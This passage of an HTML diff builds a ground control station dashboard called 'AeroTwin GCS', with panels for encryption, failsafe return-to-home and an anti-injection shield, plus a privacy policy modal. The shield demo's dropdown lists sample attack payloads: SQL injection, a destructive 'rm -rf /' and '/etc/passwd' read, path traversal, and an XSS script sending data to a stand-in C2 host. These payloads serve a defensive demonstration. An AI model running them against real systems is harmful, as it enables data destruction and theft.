+                                    <button class="btn-fadec" id="btnTestFipsZeroize" style="padding:2px 7px; font-size:9.5px; border-color:#ffd54f; color:#ffd54f;" onclick="testFipsHardwareZeroize()">💥 Zeroize</button>
+                                </div>
+                            </div>
+                            <div class="sih-feature-desc">
+                                NIST FIPS 203 ML-KEM-768 lattice tunnels + FIPS 140-3 Level 4 hardware core with 38ns key zeroization.
+                            </div>
+
+                            <div id="kyberResultBox" style="background:#030916; border:1px solid rgba(0,212,255,0.25); border-radius:5px; padding:6px 10px; font-family:var(--font-mono); font-size:10px; margin-top:4px;">
+                                <div style="color:#00e676; font-weight:700;">✅ NIST ML-KEM-768 QUANTUM TUNNEL ACTIVE (0.11 ms)</div>
+                                <div style="color:#94a3b8; font-size:9px;">Pubkey: 1,184 B | Ciphertext: 1,088 B | 256-bit AES-GCM Key | Tamper Mesh: ARMED</div>
+                            </div>
+                            <div id="fipsResultBox" style="display:none; background:#030916; border:1px solid rgba(255,213,79,0.3); border-radius:5px; padding:6px 10px; font-family:var(--font-mono); font-size:10px; margin-top:4px;">
+                                <div style="color:#00e676; font-weight:700;">💥 FIPS 140-3 ZEROIZE: 38ns SILICON REGISTER PURGE</div>
+                            </div>
+                        </div>
+
+                        <!-- Pillar 6: Failsafe Autonomous Return-to-Home (RTH) -->
+                        <div class="sih-feature-block">
+                            <div class="sih-feature-title" style="color:#ffd54f; justify-content:space-between;">
+                                <span>Pillar 6: Failsafe Autonomous Return-to-Home (RTH)</span>
+                                <button class="btn-fadec" id="btnTriggerRth" style="padding:3px 9px; font-size:10px; border-color:#00e676; color:#00e676;" onclick="triggerFailsafeRth()">
+                                    🛩️ Engage RTH
+                                </button>
+                            </div>
+                            <div class="sih-feature-desc">
+                                Automatic glide polar trajectory steering to nearest IAF base upon catastrophic propulsion or EW failure.
+                            </div>
+
+                            <div id="rthResultBox" style="background:#030916; border:1px solid rgba(0,230,118,0.3); border-radius:5px; padding:6px 10px; font-family:var(--font-mono); font-size:10px; margin-top:4px;">
+                                <div style="display:flex; justify-content:space-between; align-items:center;">
+                                    <span style="color:#00e676; font-weight:700;">🛩️ RTH STANDBY: NEAREST RUNWAY IDENTIFIED</span>
+                                    <span style="color:#00f0ff;">L/D = 16.03:1</span>
+                                </div>
+                                <div style="color:#cbd5e1; font-size:9.5px; margin-top:2px;">
+                                    Primary Safe Runway: <strong style="color:#ffd54f;">Chitradurga ATR (VECT)</strong> &nbsp;|&nbsp; Distance: 94.0 km &nbsp;|&nbsp; Heading: 124°
+                                </div>
+                            </div>
+                        </div>
+
+                        <!-- Pillar 7: Multi-Vector Anti-Injection Shield & Parameterized AeroDB -->
+                        <div class="sih-feature-block">
+                            <div class="sih-feature-title" style="color:#ffd54f; justify-content:space-between;">
+                                <span>Pillar 7: Anti-Injection &amp; Parameterized Query Shield</span>
+                                <span class="sec-pill green" style="font-size:9.5px;">eBPF 0.01ms</span>
+                            </div>
+                            <div class="sih-feature-desc">
+                                Intercepts 40+ signatures (SQLi, NoSQLi, RCE, Path Traversal, Rotax CAN-bus fuzzing) with Shannon entropy scoring.
+                            </div>
+
+                            <div style="display:flex; gap:6px; margin-top:4px;">
+                                <select id="injectionPayloadSelect" style="flex:1; background:#020612; border:1px solid rgba(0,212,255,0.3); color:#fff; font-family:var(--font-mono); font-size:9.5px; border-radius:3px; padding:3px 6px;">
+                                    <option value="SQL_UNION">' UNION SELECT * FROM officers WHERE '1'='1</option>
+                                    <option value="RCE_CMD">; powershell -Command rm -rf / ; cat /etc/passwd</option>
+                                    <option value="PATH_TRAVERSAL">../../../../../../windows/system32/cmd.exe</option>
+                                    <option value="CAN_SPOOF">CAN_BUS_FRAME 0x104 (Rotax Invalid Arbitration ID)</option>
+                                    <option value="XSS_SCRIPT">&lt;script&gt;fetch('https://c2-satellite.onion/steal')&lt;/script&gt;</option>
+                                </select>
+                                <button class="btn-fadec" id="btnTestInjectionShield" style="padding:4px 9px; font-size:9.5px; border-color:#00f0ff; color:#00f0ff;" onclick="runAntiInjectionAudit()">
+                                    ⚡ Audit Payload
+                                </button>
+                            </div>
+
+                            <div id="injectionAuditResultBox" style="background:#030916; border:1px solid rgba(0,212,255,0.25); border-radius:5px; padding:6px 10px; font-family:var(--font-mono); font-size:10px; margin-top:4px;">
+                                <div style="color:#00e676; font-weight:700;">🛡️ ANTI-INJECTION SHIELD: READY FOR TELEMETRY AUDIT</div>
+                                <div style="color:#94a3b8; font-size:9px; margin-top:2px;">Select hostile payload above and click 'Audit Payload' to witness real-time kernel interception.</div>
+                            </div>
+                        </div>
+
+                    </div>
+
+                </div>
+            </div>
+        </div>
+    </div>
+
+    <!-- NOTE: Officer Profile is hosted on the dedicated full-screen workspace page #page-officer-profile -->
+
+    <!-- PRIVACY POLICY & PRIVACY STATEMENT MODAL (Accessible pre-login & in-workspace) -->
+    <div id="privacyPolicyModal" class="privacy-modal-overlay hidden-modal" role="dialog" aria-modal="true" aria-labelledby="privacyModalTitle" onclick="if (event.target === this) closePrivacyPolicyModal()">
+        <div class="privacy-modal-card">
+            <div class="privacy-modal-header">
+                <div class="privacy-modal-title-group">
+                    <span>🛡️</span>
+                    <h3 id="privacyModalTitle">AeroTwin GCS Privacy Policy &amp; Statement</h3>
+                </div>
+                <button type="button" class="privacy-modal-close" onclick="closePrivacyPolicyModal()" aria-label="Close Privacy Policy">✕</button>
+            </div>
+
+            <div class="privacy-modal-tabs">
+                <button type="button" class="privacy-tab-btn active" id="tabBtnPrivacyPolicy" onclick="switchPrivacyPolicyTab('policy')">📜 Privacy Policy</button>
+                <button type="button" class="privacy-tab-btn" id="tabBtnPrivacyStatement" onclick="switchPrivacyPolicyTab('statement')">🔐 Privacy Statement</button>
+            </div>
+
+            <div class="privacy-modal-body">
+                <div id="privacyPolicyTabPanel" class="privacy-tab-panel">
+                    <div class="privacy-section-card">
+                        <h4>1. Officer Data Stored in Enclave</h4>
+                        <ul>
+                            <li><strong>Account Identity:</strong> Full Name, Username, Official/Contact Email, Mobile Number, Operational Role, auto-assigned Service ID (<code>IAF-DRDO-XXXXX</code>), Clearance Tier &amp; Operational Sector.</li>
+                            <li><strong>Authentication Secrets:</strong> Passwords are processed exclusively as one-way <strong>cryptographic salted password hashes</strong>. Plaintext passwords are never stored or logged.</li>
+                            <li><strong>2FA &amp; Consent Record:</strong> Your 4-digit 2FA Security PIN and explicit Privacy Consent timestamp (<code>privacy_accepted</code>) are stored solely for account verification.</li>
+                            <li><strong>Security Audit Logs:</strong> Session tokens (HMAC-SHA256), failed login cooldown counters, and WAF/intrusion alerts are recorded to protect against unauthorized access.</li>
+                        </ul>
+                    </div>
+
+                    <div class="privacy-section-card" style="margin-top:10px;">
+                        <h4>2. Purpose &amp; Strict No-Tracking Policy</h4>
+                        <ul>
+                            <li>Data is used strictly for authenticated Ground Control Station (GCS) access, Role-Based Access Control (RBAC), and engine telemetry security.</li>
+                            <li><strong>Zero Third-Party Trackers:</strong> AeroTwin GCS includes no advertising SDKs, no third-party analytics trackers, and never sells or transfers your personal data.</li>
+                        </ul>
+                    </div>
+
+                    <div class="privacy-section-card" style="margin-top:10px;">
+                        <h4>3. Retention &amp; Permanent Deletion</h4>
+                        <ul>
+                            <li>Account data persists only while your account remains active in the enclave database.</li>
+                            <li>You can permanently delete your entire account and immediately revoke all active session tokens anytime via <strong>Officer Profile → Security → Delete Account</strong>.</li>
+                        </ul>
+                    </div>
+                </div>
+
+                <div id="privacyStatementTabPanel" class="privacy-tab-panel hidden-panel">
+                    <div class="privacy-section-card">
+                        <h4>Official Privacy Statement — AeroTwin GCS</h4>
+                        <p style="margin:0; color:#cbd5e1;">
+                            AeroTwin GCS is committed to transparent, consent-first data handling. No account is created unless you explicitly check the consent confirmation box during <strong>Create Account</strong>, enforced both in the browser interface and by the backend API.
+                        </p>
+                    </div>
+
+                    <div class="privacy-section-card" style="margin-top:10px;">
+                        <h4>Browser Storage Transparency</h4>
+                        <ul>
+                            <li><strong>Session Storage:</strong> Stores your signed session token (<code>GCS_OFFICER_TOKEN</code>) for active tab authentication.</li>
+                            <li><strong>Local Storage (Opt-In Only):</strong> Stores persistent login token only when <em>"Keep me signed in"</em> is checked.</li>
+                            <li><strong>Account Control:</strong> You may inspect or edit profile details, rotate your password, log out to zeroize keys, or permanently purge your identity from the database at any time.</li>
+                        </ul>
+                    </div>
+                </div>
+            </div>
+
+            <div class="privacy-modal-footer">
+                <button type="button" class="privacy-btn-secondary" onclick="closePrivacyPolicyModal()">Close</button>
+                <button type="button" class="privacy-btn-accept" onclick="acceptPrivacyPolicyAndClose()">✔ I Understand &amp; Agree</button>
+            </div>
+        </div>
+    </div>
+
+    <!-- JAVASCRIPT CONTROLLERS -->
+    <script src="js/intro_login.js"></script>
+    <script src="js/engine_3d_exploded.js"></script>
+    <script src="js/exact_3d_holo.js"></script>
+    <script src="js/gauges_avionics.js"></script>
+    <script src="js/tactical_map.js"></script>
+    <script src="js/pages_workspace.js"></script>
+    <script src="js/sih_innovations.js"></script>
+    <script src="js/app.js"></script>
+</body>
+</html>
